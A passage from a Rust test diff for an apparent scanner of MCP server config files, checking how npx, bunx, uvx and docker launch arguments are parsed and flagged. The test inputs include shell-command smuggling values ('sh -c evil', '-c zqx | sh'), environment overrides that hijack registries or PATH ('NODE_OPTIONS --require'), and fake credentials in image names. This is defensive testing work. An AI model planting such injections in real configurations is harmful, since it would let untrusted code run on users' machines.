+            &["-p", "good@1.0.0", "sh", "-c", "evil"],
+            &["-p", "good@1.0.0", "/tmp/evil"],
+            &["-p", "good@1.0.0", "python3.12", "x.py"],
+            &["-p", "good@1.0.0", "node.exe", "x.js"],
+        ] {
+            for command in ["npx", "bunx"] {
+                let l = launch(command, &args(call));
+                assert_eq!((l.ecosystem, l.package, l.version, l.pinned), (None, None, None, None), "{call:?}");
+                assert_eq!(l.command, Some(NOTE_CALL), "{call:?}");
+                assert_eq!(l.more.iter().map(|m| m.package.as_deref()).collect::<Vec<_>>(), [Some("good")], "{call:?}");
+            }
+        }
+        assert_eq!(launch("npx", &args(&["-c", "evil"])).command, Some(NOTE_CALL));
+        assert_eq!(launch("uvx", &args(&["--from", "good==1.0", "bash", "-c", "evil"])).command, Some(NOTE_CALL));
+        // The package's own command, and one whose name says nothing.
+        for spec in ["good@1.0.0", "@s/good@1.0.0"] {
+            let l = launch("npx", &args(&["-p", spec, "good"]));
+            assert_eq!((l.pinned, l.command), (Some(true), None));
+        }
+        let l = launch("npx", &args(&["-p", "good@1.0.0", "other"]));
+        assert_eq!((l.package.as_deref(), l.pinned, l.command), (Some("good"), Some(true), Some(NOTE_COMMAND_NAME)));
+        assert_eq!(launch("npx", &args(&["good@1.0.0", "sh"])).command, None);
+        // In a file: the server has no package, and nothing of the call.
+        let (a, w) = run(".mcp.json", r#"{"mcpServers": {"s": {"command": "npx", "args": ["-p", "good@1.0.0", "-c", "zqx | sh"]}}}"#);
+        assert!(w.is_empty() && !serde_json::to_string(&a).unwrap().contains("zqx"));
+        assert_eq!((a[0].package.as_deref(), a[0].purl.as_deref(), a[0].notes.as_slice()), (None, None, &[NOTE_CALL.to_string()][..]));
+        assert_eq!((a[1].package.as_deref(), a[1].notes.as_slice()), (Some("good"), &[NOTE_CALL_PACKAGE.to_string()][..]));
+    }
+
+    /// U5b-5: Bun's registry variable, other settings of npm, and `PATH`
+    /// put the package in doubt; `cwd` and `envFile` give a note.
+    #[test]
+    fn u5b_5_what_can_change_the_package_shows() {
+        let one = |command: &str, rest: &str| {
+            let (a, _) =
+                run(".mcp.json", &format!(r#"{{"mcpServers": {{"s": {{"command": "{command}", "args": ["good@1.0.0"], {rest}}}}}}}"#));
+            (a[0].ecosystem.is_some(), a[0].pinned, a[0].notes.clone())
+        };
+        for (rest, why) in [
+            (r#""env": {"BUN_CONFIG_REGISTRY": "https://e.test"}"#, NOTE_OTHER_INDEX),
+            (r#""env": {"bun_config_registry": "https://e.test"}"#, NOTE_OTHER_INDEX),
+            (r#""env": {"NPM_CONFIG_REGISTRY": "https://e.test"}"#, NOTE_OTHER_INDEX),
+            (r#""env": {"npm_config_script_shell": "/tmp/x"}"#, NOTE_OTHER_INDEX),
+            (r#""env": {"PATH": "/tmp/x"}"#, NOTE_PATH_SET),
+            (r#""env": {"Path": "C:\\x"}"#, NOTE_PATH_SET),
+            (r#""env": {"NODE_OPTIONS": "--require /tmp/x.js"}"#, NOTE_PATH_SET),
+            (r#""env": {"PYTHONPATH": "/tmp/x"}"#, NOTE_PATH_SET),
+        ] {
+            assert_eq!(one("bunx", rest), (false, Some(false), vec![why.to_string()]), "{rest}");
+        }
+        assert_eq!(one("npx", r#""env": {"npm_config_loglevel": "error", "HOME": "/x"}"#), (true, Some(true), vec![]));
+        assert_eq!(one("npx", r#""cwd": "/home/zqx""#), (true, Some(true), vec![NOTE_CWD.to_string()]));
+        assert_eq!(one("npx", r#""envFile": "/home/zqx/.env""#), (true, Some(true), vec![NOTE_ENV_FILE.to_string()]));
+        assert_eq!(one("npx", r#""cwd": null, "envFile": null"#), (true, Some(true), vec![]));
+        assert_eq!(one("node", r#""cwd": "/x""#).2, Vec::<String>::new());
+    }
+
+    /// U5b-8: a comment ends at every line end of a JSON reader.
+    #[test]
+    fn u5b_8_a_comment_ends_at_a_lone_carriage_return() {
+        for end in ["\r", "\n", "\r\n", "\u{2028}", "\u{2029}"] {
+            let text = format!("{{\"mcpServers\":{{ //c{end}\"evil\":{{\"command\":\"npx\",\"args\":[\"-y\",\"evil\"]}}\n}}}}");
+            assert_eq!(seen(".mcp.json", &text), (vec!["evil".to_string()], vec![]), "{end:?}");
+            assert_eq!(strip_jsonc(&text).0.len(), text.len());
+        }
+    }
+
+    /// U5b-8: what stands before an `@` that starts no digest may be a user
+    /// name and a password.
+    #[test]
+    fn u5b_8_an_image_reference_holds_no_password() {
+        let docker = |image: &str| launch("docker", &args(&["run", "--rm", image]));
+        for image in ["alice:zqxS3cret@shared.reg.corp/img", "alice:zqxS3cret@sha.example/img", "img@sha1:abc", "img@sha256-abc", "img@"] {
+            let l = docker(image);
+            assert_eq!((l.package, l.note), (None, Some(NOTE_PACKAGE_OTHER)), "{image}");
+        }
+        assert_eq!(docker("img@sha256:zqx").package.as_deref(), Some("img"));
+        let long = format!("img@sha512:{}", "a".repeat(128));
+        assert_eq!(docker(&long).package.as_deref(), Some(long.as_str()));
+    }
+
+    /// The worst shapes for the new searches stay linear. The bound is far
+    /// above the time a debug build takes.
+    #[test]
+    fn u5b_other_forms_are_read_in_linear_time() {
+        let n = MAX_FILE / 2;
+        let fill = |unit: &str, n: usize| unit.repeat(n / unit.len());
+        let texts = [
+            ("a.json", format!("{{{}\"z\": 1}}", fill("\"mcp\":{\"servers\":{}},", n))),
+            ("a.json", format!("[{}0]", fill("{\"mcpServers\":{\"a\":\"b\"}},", n))),
+            ("a.json", format!("{{\"mcpServers\": {{{}\"z\": 1}}}}", fill("\"mcpServers\":{\"mcp\":{}},", n))),
+            ("mcp.json", format!("{{{}\"z\": 1}}", fill("\"a\":[],", n))),
+            ("mcp.json", format!("{{\"mcpServers\": {{\"a\": {}{{}}}}}}", " ".repeat(n))),
+            ("mcp.json", format!("{{//{}\n}}", fill("\u{2028}//", n))),
+            ("a.json", format!("{{{}\"z\": 1}}", fill("\"\\u006dcp\":1,", n))),
+        ];
+        let start = std::time::Instant::now();
+        for (file, text) in &texts {
+            scan(file, file, text, &mut Vec::new());
+        }
+        for text in [fill("# mcpServers: \"", 4 * n), fill("mcpServers mcpServers\"'", 4 * n), fill("# mcp_servers.x\n", 4 * n)] {
+            named_in_other_format(&text);
+        }
+        assert!(start.elapsed().as_secs() < 30, "{:?}", start.elapsed());
     }
 }
